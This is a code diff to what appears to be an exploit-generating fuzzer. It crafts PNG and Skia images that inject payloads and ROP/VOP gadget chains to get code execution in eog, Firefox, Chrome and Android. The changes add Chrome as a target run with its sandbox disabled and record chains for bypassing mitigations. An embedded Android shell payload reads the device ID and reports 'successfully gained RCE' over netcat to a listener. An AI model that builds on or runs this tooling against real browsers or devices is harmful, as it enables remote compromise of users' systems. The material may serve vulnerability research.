@@ -464,6 +464,9 @@ def _run_async_server(port: int, log_file: str, shutdown_event: threading.Event 
     """
     loop = None
     try:
+        #set socket options for reuse address and port to avoid "address already in use" errors on restart
+        socket.setdefaulttimeout(1)
+        socket.socket(socket.AF_INET, socket.SOCK_STREAM).setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
         loop = asyncio.new_event_loop()
         asyncio.set_event_loop(loop)
         
@@ -1558,13 +1561,16 @@ def start_netcat_listener(port: int = 24444, log_dir: str = os.path.join("logs",
         use_async: Use async server (True) or netcat fallback (False).
     """
     log_f = None
+    port_listening = False
+
+
     try:
         if not os.path.isabs(log_dir):
             log_dir = os.path.join(ROOT_DIR, log_dir)
         log_dir = os.path.abspath(log_dir)
         os.makedirs(log_dir, exist_ok=True)
         nc_output_file = os.path.join(log_dir, f"netcat_{int(time.time())}.log")
-        
+
         # Try async server first (default)
         if use_async:
             try:
@@ -2660,6 +2666,11 @@ def detect_cfi_bti_mitigations(viewer_name: str, crash_log: Optional[str] = None
             mitigation_info["bypass_chains"]["DOP"] = "works"
             mitigation_info["bypass_chains"]["PAC_ROP"] = "works"
             mitigation_info["bypass_chains"]["PAC_DOP"] = "works"
+        elif viewer_name == "chrome":
+            mitigation_info["recommended_chains"] = ["VOP", "DOP", "ROP"]
+            mitigation_info["bypass_chains"]["VOP"] = "works"
+            mitigation_info["bypass_chains"]["DOP"] = "works"
+            mitigation_info["bypass_chains"]["ROP"] = "works"
         elif viewer_name == "png_consumer":
             mitigation_info["recommended_chains"] = ["ROP"]
             mitigation_info["bypass_chains"]["ROP"] = "works"
@@ -3019,6 +3030,9 @@ def inject_payload_with_leaks(file_path: str, payload: Union[str, bytes], trigge
         elif viewer_name == "eog" and vop_available and fuzz_type in ["metadata_trigger", "overflow"]:
             chain_type = "VOP"
             logger.info(f"EOG detected with VOP available - using VOP chain for {fuzz_type}")
+        elif viewer_name == "chrome" and vop_available:
+            chain_type = "VOP"
+            logger.info("Chrome detected with VOP available - using VOP chain")
         elif vop_available and os.environ.get("FORCE_VOP"):
             chain_type = "VOP"
             logger.info("VOP gadgets detected and FORCE_VOP enabled - using VOP chain")
@@ -3367,7 +3381,14 @@ class UnifiedFuzzer:
         # Define the path to the virtual environment python executable
         venv_python = resolve_python_executable()
         self.device = resolve_training_device()
-        self.gadget_names = ["pop_x0_x1_ret", "ldr_x0_x1_br_x0", "vop_ldr_str_q0", "pacia_x30", "autia_x30", "ldraa_x0_x1", "blraa_x0", "vop_ldr_d0_x1", "vop_str_d0_x0"]
+        self.gadget_names = [
+            "pop_x0_x1_ret", "ldr_x0_x1_br_x0", "vop_ldr_str_q0",
+            "pacia_x30", "autia_x30", "ldraa_x0_x1", "blraa_x0",
+            "vop_ldr_d0_x1", "vop_str_d0_x0", "gadget_vop_fmov",
+            "gadget_vop_ldr_str_q0", "vop_ldr_str_d0",
+            "vop_fmov_x0_d0", "vop_fmov_d0_x1", "vop_dup_q0_x1",
+            "vop_str_q0_sp", "vop_ldr_q0_sp",
+        ]
         self.address_samples = []
         self.use_oracle = True
         self.oracle_accuracy = 0.0
@@ -3375,6 +3396,7 @@ class UnifiedFuzzer:
             {"name": "png_consumer", "cmd": ["./png_consumer"]},
             {"name": "eog", "cmd": ["/usr/bin/eog"]},
             {"name": "firefox", "cmd": [resolve_viewer_path("firefox"), "--headless", "-chrootClient", "0", "-sandboxreporter", "--disable-sandbox", "--no-remote"]},
+            {"name": "chrome", "cmd": ["/usr/bin/google-chrome", "--headless=new", "--no-sandbox", "--disable-gpu", "--disable-dev-shm-usage"]},
             {"name": "PIL", "cmd": [venv_python, "pil_loader.py"]} # Ensure absolute path for venv python
         ]
         address_feature_dim = (
@@ -3801,7 +3823,9 @@ class UnifiedFuzzer:
         if not (self.use_intelligent or self.use_advisor):
             logger.warning("ML model training skipped: Intelligent/Advisor mode not enabled.")
             return
-
+        #patch: if data_dir exists under samples/ instead of root change the path!
+        data_dirs = [os.path.join(ROOT_DIR, "samples", d) if not os.path.isabs(d) else d for d in data_dirs]
+        
         logger.info(f"Loading and processing historical data from {data_dirs}...")
         samples = load_and_process_data(data_dirs)
 
@@ -4058,7 +4082,13 @@ class UnifiedFuzzer:
             return None
         viewer_process = None
         try:
-            cmd = viewer_cmd_full + [file_path]
+            if viewer_cmd_full[0] == "/usr/bin/google-chrome":
+                cmd = viewer_cmd_full + [
+                    f"--user-data-dir=/tmp/chrome-fuzzer-{unique_id}",
+                    Path(os.path.abspath(file_path)).as_uri(),
+                ]
+            else:
+                cmd = viewer_cmd_full + [file_path]
             viewer_process = subprocess.Popen(cmd, stdout=subprocess.PIPE, stderr=subprocess.PIPE, env=env)
             viewer_pid = viewer_process.pid
             key = f"{unique_id}:{file_path}"
@@ -4143,7 +4173,13 @@ class UnifiedFuzzer:
                 else:
                     # Fallback to regular execution if suspended startup fails
                     logger.warning(f"Failed to start {viewer['name']} suspended, falling back to regular execution")
-                    cmd = viewer["cmd"] + [file_path]
+                    if viewer["name"] == "chrome":
+                        cmd = viewer["cmd"] + [
+                            f"--user-data-dir=/tmp/chrome-fuzzer-{unique_id}",
+                            Path(os.path.abspath(file_path)).as_uri(),
+                        ]
+                    else:
+                        cmd = viewer["cmd"] + [file_path]
                     
                     # Run viewer WITHOUT instrumentation SO for payload execution
                     # (SO is only used for diagnostics if payload execution fails)
@@ -4156,7 +4192,7 @@ class UnifiedFuzzer:
                     else:
                         proc = subprocess.Popen(cmd, stdout=subprocess.PIPE, stderr=subprocess.PIPE, env=env_for_run, text=True)
                     try:
-                        if viewer["name"] in ["eog", "firefox"]:
+                        if viewer["name"] in ["eog", "firefox", "chrome"]:
                             logger.debug(f"External viewer {viewer['name']} started; waiting briefly for startup")
                             time.sleep(5)
                         else:
@@ -4255,7 +4291,7 @@ class UnifiedFuzzer:
             return "SUCCESS", None # Return None for fitting_info when successful
 
         # Payload execution not confirmed; retry WITH instrumentation SO for diagnostics
-        if viewer["name"] in ["eog", "firefox"]:
+        if viewer["name"] in ["eog", "firefox", "chrome"]:
             so_path = os.path.abspath("./png_instrumentation.so")
             if os.path.exists(so_path):
                 logger.info(f"Payload execution not confirmed for {viewer['name']}. Retrying WITH instrumentation SO for diagnostic information.")
@@ -4269,7 +4305,13 @@ class UnifiedFuzzer:
                     env_with_instrument["LD_PRELOAD"] = f"{so_path}:{current_ld_preload}" if current_ld_preload else so_path
                     logger.debug(f"Injected instrumentation SO into {viewer['name']} for diagnostics: {so_path}")
                     
-                    cmd = viewer["cmd"] + [file_path]
+                    if viewer["name"] == "chrome":
+                        cmd = viewer["cmd"] + [
+                            f"--user-data-dir=/tmp/chrome-fuzzer-{unique_id}",
+                            Path(os.path.abspath(file_path)).as_uri(),
+                        ]
+                    else:
+                        cmd = viewer["cmd"] + [file_path]
                     logger.debug(f"Re-running viewer WITH instrumentation for diagnostics: {' '.join(cmd)}")
                     if viewer["name"] == "png_consumer":
                         proc = subprocess.Popen(cmd, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL, env=env_with_instrument, text=False)
@@ -5461,6 +5503,9 @@ def recalculate_png_checksum(content: bytes) -> bytes:
 
 def create_skia_sample(test_file_path, payload, unique_id, viewer_name, fuzz_type, current_payload_offset, current_trigger_offset) -> bool:
     """Creates a Skia sample with the given payload and parameters."""
+
+    injection_success = False
+
     try:
         # Ensure the test file exists
         if not os.path.exists(test_file_path):
@@ -5476,8 +5521,6 @@ def create_skia_sample(test_file_path, payload, unique_id, viewer_name, fuzz_typ
 
 
         
-
-        injection_success = False
 
         android_payload = f"settings get secure android_id| system/bin/echo \'{unique_id} successfully gained RCE \' '| /system/bin/nc localhost 24444"
         #pad the payload to ensure it fits within the allocated space for replacing the previous payload, and to avoid buffer overflow issues. The padding length should be calculated based on the original payload size and the new payload size.
@@ -5514,7 +5557,25 @@ def create_skia_sample(test_file_path, payload, unique_id, viewer_name, fuzz_typ
     except Exception as e:
         logger.error(f"Exception during Skia sample creation: {e}")
         return False
-    
+
+    #if image_loader exists, capture the image_loader output:
+    if injection_success:
+        try:
+            image_loader_path = "./image_loader"  # Assuming image_loader is in the current directory
+            if os.path.exists(image_loader_path):
+                logger.info(f"Running image_loader on {new_test_file_path} to capture output...")
+                result = subprocess.run([image_loader_path, new_test_file_path], capture_output=True, text=True, timeout=10)
+                logger.info(f"image_loader output:\n{result.stdout}")
+                if result.stderr:
+                    logger.warning(f"image_loader errors:\n{result.stderr}")
+            else:
+                logger.warning("image_loader executable not found; skipping output capture.")
+        except Exception as e:
+            logger.error(f"Error running image_loader: {e}")
+
+    return injection_success
+
+
 def main(args):
 
 
